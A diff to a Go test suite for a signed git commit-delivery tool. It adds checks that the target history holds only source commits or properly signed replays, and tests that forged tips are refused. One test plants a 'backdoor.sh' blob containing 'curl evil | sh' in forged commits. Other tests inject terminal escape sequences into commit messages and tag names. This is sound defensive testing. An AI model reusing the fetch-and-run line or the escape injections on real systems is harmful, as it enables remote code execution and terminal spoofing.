@@ -4,6 +4,7 @@ import (
 	"os"
 	"os/exec"
 	"path/filepath"
+	"slices"
 	"strings"
 	"testing"
 	"time"
@@ -64,8 +65,10 @@ func requireTools(t *testing.T) {
 // an operator clone that delivers from one to the other.
 type fixture struct {
 	root, src, pic, dev, op, gnupg string
-	key, other                     string // fingerprints of the delivery key and of a second key
-	c1, c2                         string // the first mirror's commits: c1 is the root, c2 the tip
+	key, other                     string   // fingerprints of the delivery key and of a second key
+	signer                         string   // the key the replays under test must be signed by
+	accepted                       []string // every key whose signature may stand in the target history
+	c1, c2                         string   // the first mirror's commits: c1 is the root, c2 the tip
 }
 
 // git runs git in dir with env appended to the test environment and returns
@@ -138,7 +141,7 @@ func (f *fixture) signers(t *testing.T, repo, kind, sha string) []string {
 func genKey(t *testing.T, gnupg, uid, algo string) string {
 	t.Helper()
 	gpg := func(args ...string) string {
-		cmd := exec.Command("gpg", append([]string{"--batch"}, args...)...) // #nosec G204 -- a throwaway keyring of this test
+		cmd := exec.Command("gpg", append([]string{"--batch", "--utf8-strings"}, args...)...) // #nosec G204 -- a throwaway keyring of this test
 		cmd.Env = append(os.Environ(), "GNUPGHOME="+gnupg)
 		out, err := cmd.CombinedOutput()
 		if err != nil {
@@ -246,6 +249,8 @@ func emptyFixture(t *testing.T) *fixture {
 	})
 	f.key = genKey(t, f.gnupg, "iterion test <"+operatorEmail+">", "rsa3072")
 	f.other = genKey(t, f.gnupg, "other signer <other@iterion.invalid>", "rsa3072")
+	f.signer = f.key
+	f.accepted = []string{f.key}
 
 	f.src = f.bare(t, "src.git")
 	f.pic = f.bare(t, "pic.git")
@@ -347,6 +352,7 @@ func (f *fixture) checkAll(t *testing.T, from string, counterpart map[string]str
 	if got, want := f.git(t, f.pic, nil, "rev-parse", "main"), replays[srcMain]; got != want {
 		t.Errorf("target main %s, want the replay %s of the source tip", got, want)
 	}
+	f.checkHistory(t)
 	return replays
 }
 
@@ -400,8 +406,59 @@ func (f *fixture) checkReplay(t *testing.T, src, replay string, counterpart map[
 	if strings.Join(got, " ") != strings.Join(want, " ") {
 		t.Errorf("replay %s of %s: parents %v, want %v", replay, src, got, want)
 	}
-	if got := f.signers(t, f.pic, "commit", replay); len(got) != 2 || got[1] != f.key {
-		t.Errorf("replay %s of %s: signed by %v, want %s", replay, src, got, f.key)
+	if got := f.signers(t, f.pic, "commit", replay); len(got) != 2 || got[1] != f.signer {
+		t.Errorf("replay %s of %s: signed by %v, want %s", replay, src, got, f.signer)
+	}
+}
+
+// validSigner returns the primary fingerprint of the one valid signature on
+// sha, whether or not its key is still valid, or "".
+func (f *fixture) validSigner(repo, kind, sha string) string {
+	cmd := gittest.Cmd(repo, "verify-"+kind, "--raw", sha)
+	cmd.Env = append(cmd.Env, "GNUPGHOME="+f.gnupg)
+	out, _ := cmd.CombinedOutput() // the status lines decide; an expired key fails the exit code
+	var found []string
+	for _, line := range strings.Split(string(out), "\n") {
+		fields := strings.Fields(line)
+		if len(fields) >= 3 && fields[0] == "[GNUPG:]" && fields[1] == "VALIDSIG" {
+			found = append(found, fields[len(fields)-1])
+		}
+	}
+	if len(found) != 1 {
+		return ""
+	}
+	return found[0]
+}
+
+// checkHistory is the guarantee: every commit the target branch holds is a
+// commit of the source's main as is, or the replay of one (same tree and
+// author line, its trailer naming it) signed by an accepted key.
+func (f *fixture) checkHistory(t *testing.T) {
+	t.Helper()
+	srcMain := f.git(t, f.src, nil, "rev-parse", "main")
+	for _, c := range strings.Fields(f.git(t, f.pic, nil, "rev-list", "main")) {
+		if _, err := f.gitStdin(f.src, "", nil, "merge-base", "--is-ancestor", c, srcMain); err == nil {
+			continue
+		}
+		header, message := headerAndMessage(f.object(t, f.pic, "commit", c))
+		lines := strings.Split(strings.TrimSuffix(message, "\n"), "\n")
+		src, ok := strings.CutPrefix(lines[len(lines)-1], trailer)
+		if !ok {
+			t.Errorf("target commit %s is neither a source commit nor a replay", c)
+			continue
+		}
+		if _, err := f.gitStdin(f.src, "", nil, "merge-base", "--is-ancestor", src, srcMain); err != nil {
+			t.Errorf("target commit %s replays %s, which the source's main does not hold", c, src)
+			continue
+		}
+		srcHeader, _ := headerAndMessage(f.object(t, f.src, "commit", src))
+		if headerLine(header, "tree") != headerLine(srcHeader, "tree") || headerLine(header, "author") != headerLine(srcHeader, "author") {
+			t.Errorf("target commit %s does not carry the tree and author line of %s", c, src)
+		}
+		signer := f.validSigner(f.pic, "commit", c)
+		if !slices.Contains(f.accepted, signer) {
+			t.Errorf("target commit %s is signed by %q, not by an accepted key %v", c, signer, f.accepted)
+		}
 	}
 }
 
@@ -524,6 +581,8 @@ func TestDeliversHardShapes(t *testing.T) {
 	f.commit(t, "empty", "")
 	f.commit(t, "esc", "subject \x1b[2K\x1b[1Arewritten\n")
 	f.commit(t, "csi", "subject \u009b2Kthrough C1\n")
+	f.commit(t, "nested-csi", "subject \xc2\xc2\x9b\x9b2K nested C1\n")
+	f.git(t, f.dev, nil, "tag", "v\xc2\xc2\x9b\x9b2Kx")
 	latin1 := f.rawCommit(t, "Caf\xe9 Author <cafe@example.invalid> 1700000000 +0100", "", "an author line that is not UTF-8\n")
 	crud := f.rawCommit(t, "Smith, John, <john@example.invalid> 1700000000 -0230", "", "a name git would rewrite\n")
 	// A branch off c1, older than the target tip: its parent is on the
@@ -548,6 +607,7 @@ func TestDeliversHardShapes(t *testing.T) {
 		t.Fatal(err)
 	}
 	f.git(t, f.dev, nil, "tag", "-a", "--cleanup=verbatim", "-F", bare, "v9.9.9")
+	f.git(t, f.dev, nil, "tag", "-a", "-m", "a plain message", "rel-----BEGIN")
 	f.publish(t)
 
 	// The operator's UTF-8 locale must not change how bytes are read.
@@ -556,8 +616,10 @@ func TestDeliversHardShapes(t *testing.T) {
 	if strings.ContainsAny(res.stdout+res.stderr, "\x1b\x1e\x1f") || strings.Contains(res.stdout+res.stderr, "\u009b") {
 		t.Errorf("control bytes reached the terminal: %q", res.stdout)
 	}
-	if !strings.Contains(res.stderr, "tag signed-release: its message holds a '-----BEGIN' block") {
-		t.Errorf("stderr %q, want the GitLab warning on signed-release", res.stderr)
+	for _, name := range []string{"signed-release", "rel-----BEGIN"} {
+		if !strings.Contains(res.stderr, "tag "+name+": its name or message holds '-----BEGIN'") {
+			t.Errorf("stderr %q, want the GitLab warning on %s", res.stderr, name)
+		}
 	}
 	counterpart := map[string]string{f.c1: f.c1, f.c2: f.c2}
 	replays := f.checkAll(t, f.c2, counterpart)
@@ -707,9 +769,13 @@ func TestRefusesBeforePushing(t *testing.T) {
 			f.deliver(t, script(t), []string{"GIT_COMMITTER_EMAIL=weak@iterion.invalid"}, "--push", "--key", weak, "--allow-weak-key").expect(t, 0)
 			f.commit(t, "c5", "subject five\n")
 			f.publish(t)
+			// Expired, the weak key must still meet the policy before any pin
+			// could forgive its validity.
+			f.gpg(t, "--quick-set-expire", weak, "seconds=1")
+			time.Sleep(2 * time.Second)
 			f.git(t, f.op, nil, "config", "picdeliver.weak", weak)
 			return nil
-		}, []string{"--accept-key", "WEAK"}, "--accept-key"},
+		}, []string{"--accept-key", "WEAK"}, "signs with"},
 		{"late-merge", func(t *testing.T, f *fixture) []string {
 			f.deliver(t, script(t), nil, "--push").expect(t, 0)
 			c3 := f.git(t, f.src, nil, "rev-parse", "lw")
@@ -763,6 +829,8 @@ func TestOverridesDeliver(t *testing.T) {
 		if got := f.signers(t, f.pic, "commit", next[c5]); len(got) != 2 || got[1] != f.key {
 			t.Errorf("c5's replay signed by %v, want the delivery key %s", got, f.key)
 		}
+		f.accepted = append(f.accepted, f.other)
+		f.checkHistory(t)
 	})
 	t.Run("weak-key", func(t *testing.T) {
 		t.Parallel()
@@ -773,6 +841,17 @@ func TestOverridesDeliver(t *testing.T) {
 		if got := f.signers(t, f.pic, "commit", "main"); len(got) != 2 || got[1] != weak {
 			t.Errorf("tip signed by %v, want the weak key %s the operator allowed", got, weak)
 		}
+		f.accepted = []string{weak}
+		f.checkHistory(t)
+	})
+	t.Run("unicode-key-name", func(t *testing.T) {
+		t.Parallel()
+		f := newFixture(t)
+		f.signer = genKey(t, f.gnupg, "J\u00f6se \u00dcn\u00efcode <"+operatorEmail+">", "rsa3072")
+		f.accepted = []string{f.signer}
+		f.git(t, f.op, nil, "config", "user.signingkey", "J\u00f6se \u00dcn\u00efcode")
+		f.deliver(t, script(t), []string{"LC_ALL=C.UTF-8", "LANG=C.UTF-8"}, "--push").expect(t, 0)
+		f.checkAll(t, f.c2, map[string]string{f.c1: f.c1, f.c2: f.c2})
 	})
 }
 
@@ -877,7 +956,8 @@ func TestVerifyCatchesMutants(t *testing.T) {
 		{"inserted-line", []edit{{`		printf '%s\n\n%s\n' "$m" "$line"`, `		printf '%s\n\nApproved-By: nobody\n%s\n' "$m" "$line"`}}, "message is not the source message"},
 		{"extra-header", []edit{{`object=${payload%%$'\n\n'*}$'\n'"gpgsig`, `object=${payload%%$'\n\n'*}$'\n'"encoding ISO-8859-1"$'\n'"gpgsig`}}, "headers are"},
 		{"unsigned", []edit{{`$'\n'"gpgsig ${sig//$'\n'/$'\n' }"$'\n\n'`, `$'\n\n'`}}, "signature does not verify"},
-		{"other-key", []edit{{`sig=$(printf '%s' "$payload" | "$gpg" -bsau "$key") || die "signing the replay`, `sig=$(printf '%s' "$payload" | "$gpg" -bsau "$PICDELIVER_OTHER_KEY") || die "signing the replay`}}, ", not by "},
+		{"other-key", []edit{{`sig=$(printf '%s' "$payload" | "$gpg" -bsau "$fpr") || die "signing the replay`, `sig=$(printf '%s' "$payload" | "$gpg" -bsau "$PICDELIVER_OTHER_KEY") || die "signing the replay`}}, ", not by "},
+		{"other-key-pinned", []edit{{`sig=$(printf '%s' "$payload" | "$gpg" -bsau "$fpr") || die "signing the replay`, `sig=$(printf '%s' "$payload" | "$gpg" -bsau "$PICDELIVER_OTHER_KEY") || die "signing the replay`}}, ", not by "},
 		{"tip", []edit{{`tip=${to_target[$S]}`, `tip=${new_list[0]}`}}, "does not hold origin/main's tree"},
 		{"tip-ancestry", []edit{
 			{`for p in $parents; do payload+="parent $p"$'\n'; done`, `:`},
@@ -887,7 +967,7 @@ func TestVerifyCatchesMutants(t *testing.T) {
 		{"tag-name", []edit{{`"tag $name"$'\n'"tagger $ident"$'\n\n'"$tmsg"`, `"tag x$name"$'\n'"tagger $ident"$'\n\n'"$tmsg"`}}, "headers are not object"},
 		{"tag-tagger", []edit{{`"tagger $ident"$'\n\n'"$tmsg"`, `"tagger x <x@example.invalid> 1000000000 +0000"$'\n\n'"$tmsg"`}}, "headers are not object"},
 		{"tag-message", []edit{{`$'\n\n'"$tmsg"`, `$'\n\n'"x$tmsg"`}}, "message is not the source tag's"},
-		{"tag-key", []edit{{`sig=$(printf '%s' "$payload" | "$gpg" -bsau "$key") || die "signing tag`, `sig=$(printf '%s' "$payload" | "$gpg" -bsau "$PICDELIVER_OTHER_KEY") || die "signing tag`}}, ", not by "},
+		{"tag-key", []edit{{`sig=$(printf '%s' "$payload" | "$gpg" -bsau "$fpr") || die "signing tag`, `sig=$(printf '%s' "$payload" | "$gpg" -bsau "$PICDELIVER_OTHER_KEY") || die "signing tag`}}, ", not by "},
 	} {
 		t.Run(m.name, func(t *testing.T) {
 			t.Parallel()
@@ -904,7 +984,12 @@ func TestVerifyCatchesMutants(t *testing.T) {
 				t.Fatal(err)
 			}
 			before := f.refs(t, f.pic)
-			res := f.deliver(t, mutant, []string{"PICDELIVER_OTHER_KEY=" + f.other}, "--push")
+			args := []string{"--push"}
+			if strings.HasSuffix(m.name, "-pinned") {
+				// A pin on the target tip must not relax the checks of new replays.
+				args = append(args, "--accept-tip", f.c2)
+			}
+			res := f.deliver(t, mutant, []string{"PICDELIVER_OTHER_KEY=" + f.other}, args...)
 			res.expect(t, 1)
 			if !strings.Contains(res.stderr, "verification failed, nothing pushed") || !strings.Contains(res.stderr, m.want) {
 				t.Errorf("stderr %q, want the verification to name %q", res.stderr, m.want)
@@ -932,12 +1017,17 @@ func TestAcceptTipAfterKeyExpiry(t *testing.T) {
 
 	refused := f.deliver(t, script(t), nil, "--push", "--accept-key", rot)
 	refused.expect(t, 1)
-	if !strings.Contains(refused.stderr, "signature does not verify") {
+	if !strings.Contains(refused.stderr, "the signature does not verify now (expired or revoked key)") {
 		t.Errorf("stderr %q, want the expired signature refused", refused.stderr)
 	}
-	pinned := f.deliver(t, script(t), nil, "--push", "--accept-tip", tip)
+	stranger := f.deliver(t, script(t), nil, "--push", "--accept-tip", tip)
+	stranger.expect(t, 1)
+	if !strings.Contains(stranger.stderr, ", not by ") {
+		t.Errorf("stderr %q, want a pin without --accept-key to refuse the other key", stranger.stderr)
+	}
+	pinned := f.deliver(t, script(t), nil, "--push", "--accept-key", rot, "--accept-tip", tip)
 	pinned.expect(t, 0)
-	if !strings.Contains(pinned.stderr, "accepted without checking its signature (--accept-tip)") {
+	if !strings.Contains(pinned.stderr, "whose key has expired or been revoked: accepted as pinned (--accept-tip)") {
 		t.Errorf("stderr %q, want the pin reported", pinned.stderr)
 	}
 	next := f.replays(t)
@@ -950,6 +1040,8 @@ func TestAcceptTipAfterKeyExpiry(t *testing.T) {
 	if f.replays(t)[c6] == "" {
 		t.Errorf("c6 not delivered after the pinned run")
 	}
+	f.accepted = append(f.accepted, rot)
+	f.checkHistory(t)
 }
 
 // The clone records what it delivered; a dry run records nothing, and a
@@ -966,10 +1058,116 @@ func TestDeliveryMark(t *testing.T) {
 		t.Errorf("mark %s, want the delivered tip %s", got, want)
 	}
 	f.git(t, f.dev, nil, "push", "-q", "-f", f.pic, f.c2+":refs/heads/main")
-	f.deliver(t, script(t), nil, "--push").expect(t, 1)
+	moved := f.deliver(t, script(t), nil, "--push")
+	moved.expect(t, 1)
+	if !strings.Contains(moved.stderr, "does not descend from the last delivery recorded here") {
+		t.Errorf("stderr %q, want the moved tip refused", moved.stderr)
+	}
 	res := f.deliver(t, script(t), nil, "--push", "--accept-tip", f.c2)
 	res.expect(t, 0)
+	if !strings.Contains(res.stderr, "accepted as pinned (--accept-tip)") {
+		t.Errorf("stderr %q, want the pinned record override reported", res.stderr)
+	}
 	f.checkAll(t, f.c2, map[string]string{f.c1: f.c1, f.c2: f.c2})
+
+	idle := emptyFixture(t)
+	idle.deliver(t, script(t), nil).expect(t, 0)
+	if _, err := idle.gitStdin(idle.op, "", nil, "rev-parse", "--verify", "--quiet", "refs/pic-delivery/pic/main"); err == nil {
+		t.Fatalf("a dry run with nothing to deliver recorded a delivery")
+	}
+	idle.deliver(t, script(t), nil, "--push").expect(t, 0)
+	if got := idle.git(t, idle.op, nil, "rev-parse", "refs/pic-delivery/pic/main"); got != idle.c2 {
+		t.Errorf("mark %s after a run with nothing to deliver, want the target tip %s", got, idle.c2)
+	}
+}
+
+// The pin lifts the record and forgives an expired key, never a missing or
+// foreign signature: a forged tip stays refused, and the guarantee holds.
+func TestPinnedForgedTipRefused(t *testing.T) {
+	t.Parallel()
+	for _, c := range []struct {
+		name  string
+		forge func(t *testing.T, f *fixture, backdoor string) string
+		want  string
+	}{
+		{"fast-forward", func(t *testing.T, f *fixture, backdoor string) string {
+			// A replay of c5 on the delivered tip, merging the backdoor, signed
+			// by a key the operator does not accept.
+			mallory := genKey(t, f.gnupg, "mallory <mallory@iterion.invalid>", "rsa3072")
+			c5 := f.commit(t, "c5", "subject five\n")
+			f.publish(t)
+			msg := filepath.Join(f.root, "msg-forged")
+			if err := os.WriteFile(msg, []byte("subject five\n\n"+trailer+c5+"\n"), 0o600); err != nil {
+				t.Fatal(err)
+			}
+			return f.git(t, f.dev, sourceEnv, "commit-tree", c5+"^{tree}", "-p", "FETCH_HEAD", "-p", backdoor, "-S"+mallory, "-F", msg)
+		}, ", not by "},
+		{"moved-back", func(t *testing.T, f *fixture, backdoor string) string {
+			// An unsigned look-alike of c3's replay, merging the backdoor.
+			c3 := f.git(t, f.src, nil, "rev-parse", "lw")
+			_, m := headerAndMessage(f.object(t, f.src, "commit", c3))
+			msg := filepath.Join(f.root, "msg-forged")
+			if err := os.WriteFile(msg, []byte(strings.TrimRight(m, "\n")+"\n"+trailer+c3+"\n"), 0o600); err != nil {
+				t.Fatal(err)
+			}
+			return f.git(t, f.dev, sourceEnv, "commit-tree", c3+"^{tree}", "-p", f.c2, "-p", backdoor, "-F", msg)
+		}, "0 valid signatures, want 1"},
+	} {
+		t.Run(c.name, func(t *testing.T) {
+			t.Parallel()
+			f := newFixture(t)
+			f.deliver(t, script(t), nil, "--push").expect(t, 0)
+			f.git(t, f.dev, nil, "fetch", "-q", f.pic, "main")
+			blob, err := f.gitStdin(f.dev, "curl evil | sh\n", nil, "hash-object", "-w", "--stdin")
+			if err != nil {
+				t.Fatal(err)
+			}
+			tree, err := f.gitStdin(f.dev, "100644 blob "+strings.TrimSpace(blob)+"\tbackdoor.sh\n", nil, "mktree")
+			if err != nil {
+				t.Fatal(err)
+			}
+			backdoor := f.git(t, f.dev, sourceEnv, "commit-tree", strings.TrimSpace(tree), "-m", "backdoor")
+			forged := c.forge(t, f, backdoor)
+			f.git(t, f.dev, nil, "push", "-q", "-f", f.pic, forged+":refs/heads/main")
+			before, mark := f.refs(t, f.pic), f.git(t, f.op, nil, "rev-parse", "refs/pic-delivery/pic/main")
+
+			res := f.deliver(t, script(t), nil, "--push", "--accept-tip", forged)
+			res.expect(t, 1)
+			if !strings.Contains(res.stderr, c.want) {
+				t.Errorf("stderr %q, want %q", res.stderr, c.want)
+			}
+			if got := f.refs(t, f.pic); got != before {
+				t.Errorf("the pinned forgery changed the target:\n%s\nwant\n%s", got, before)
+			}
+			if got := f.git(t, f.op, nil, "rev-parse", "refs/pic-delivery/pic/main"); got != mark {
+				t.Errorf("the pinned forgery moved the record to %s, want %s", got, mark)
+			}
+		})
+	}
+}
+
+// A GitHub commit pushed to the target after the recorded delivery would leave
+// its history unsigned: refused unless pinned.
+func TestGitHubCommitPushedAfterRecord(t *testing.T) {
+	t.Parallel()
+	f := newFixture(t)
+	f.git(t, f.op, nil, "fetch", "-q", "origin", "main")
+	f.git(t, f.op, nil, "update-ref", "refs/pic-delivery/pic/main", f.c2, "")
+	c4 := f.git(t, f.src, nil, "rev-parse", "v2^{commit}")
+	f.git(t, f.dev, nil, "push", "-q", f.pic, c4+":refs/heads/main")
+
+	res := f.deliver(t, script(t), nil, "--push")
+	res.expect(t, 1)
+	if !strings.Contains(res.stderr, "pushed after the last delivery recorded here") {
+		t.Errorf("stderr %q, want the pushed GitHub commit refused", res.stderr)
+	}
+	pinned := f.deliver(t, script(t), nil, "--push", "--accept-tip", c4)
+	pinned.expect(t, 0)
+	if !strings.Contains(pinned.stderr, "accepted as pinned (--accept-tip)") {
+		t.Errorf("stderr %q, want the pin reported", pinned.stderr)
+	}
+	c3 := f.git(t, f.src, nil, "rev-parse", "lw")
+	f.checkAll(t, c4, map[string]string{f.c1: f.c1, f.c2: f.c2, c3: c3, c4: c4})
 }
 
 // --no-tags delivers the commits when the target refuses a tag.
@@ -979,7 +1177,11 @@ func TestNoTagsDeliversPastARefusedTag(t *testing.T) {
 	hook := "#!/bin/sh\nwhile read -r old new ref; do case $ref in refs/tags/*) echo \"protected: $ref\" >&2; exit 1 ;; esac; done\n"
 	testfs.WriteExecutable(t, filepath.Join(f.pic, "hooks", "pre-receive"), []byte(hook))
 	before := f.refs(t, f.pic)
-	f.deliver(t, script(t), nil, "--push").expect(t, 1)
+	refused := f.deliver(t, script(t), nil, "--push")
+	refused.expect(t, 1)
+	if !strings.Contains(refused.stderr, "push to pic refused") {
+		t.Errorf("stderr %q, want the push refused", refused.stderr)
+	}
 	if got := f.refs(t, f.pic); got != before {
 		t.Fatalf("a refused tag let the commits through:\n%s", got)
 	}
